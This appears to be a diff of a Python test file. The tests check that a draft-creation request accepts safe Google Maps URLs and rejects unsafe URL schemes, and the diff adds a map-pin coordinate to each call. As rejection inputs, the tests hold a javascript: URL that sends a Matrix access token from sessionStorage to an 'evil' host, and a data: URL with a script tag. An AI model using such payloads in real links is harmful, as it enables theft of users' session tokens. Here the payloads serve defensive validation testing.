@@ -304,7 +304,7 @@ def test_create_draft_rejects_javascript_scheme():
     with pytest.raises(ValidationError):
         CreateDraftRequest(
             name="s", city="Mumbai", visit_date="2026-06-01",
-            google_maps_url="javascript:fetch('//evil/?t='+sessionStorage['matrix.access_token'])",
+            google_pin="28.67, 77.13", google_maps_url="javascript:fetch('//evil/?t='+sessionStorage['matrix.access_token'])",
         )
 
 
@@ -312,14 +312,14 @@ def test_create_draft_rejects_data_scheme():
     with pytest.raises(ValidationError):
         CreateDraftRequest(
             name="s", city="Mumbai", visit_date="2026-06-01",
-            google_maps_url="DATA:text/html,<script>1</script>",
+            google_pin="28.67, 77.13", google_maps_url="DATA:text/html,<script>1</script>",
         )
 
 
 def test_create_draft_accepts_https_maps_url():
     req = CreateDraftRequest(
         name="s", city="Mumbai", visit_date="2026-06-01",
-        google_maps_url="https://maps.app.goo.gl/abc123",
+        google_pin="28.67, 77.13", google_maps_url="https://maps.app.goo.gl/abc123",
     )
     assert req.google_maps_url == "https://maps.app.goo.gl/abc123"
 
@@ -330,13 +330,13 @@ def test_create_draft_coerces_schemeless_maps_url():
     # pipeline is created and the stored href stays safe.
     req = CreateDraftRequest(
         name="s", city="New Delhi", visit_date="2026-06-13",
-        google_maps_url="google.com/maps/place/Foo/@28.67,77.13",
+        google_pin="28.67, 77.13", google_maps_url="google.com/maps/place/Foo/@28.67,77.13",
     )
     assert req.google_maps_url == "https://google.com/maps/place/Foo/@28.67,77.13"
 
     req2 = CreateDraftRequest(
         name="s", city="New Delhi", visit_date="2026-06-13",
-        google_maps_url="maps.app.goo.gl/abc123",
+        google_pin="28.67, 77.13", google_maps_url="maps.app.goo.gl/abc123",
     )
     assert req2.google_maps_url == "https://maps.app.goo.gl/abc123"
 
@@ -347,7 +347,7 @@ def test_create_draft_rejects_other_explicit_scheme():
     with pytest.raises(ValidationError):
         CreateDraftRequest(
             name="s", city="Mumbai", visit_date="2026-06-01",
-            google_maps_url="ftp://evil.example/x",
+            google_pin="28.67, 77.13", google_maps_url="ftp://evil.example/x",
         )
 
 
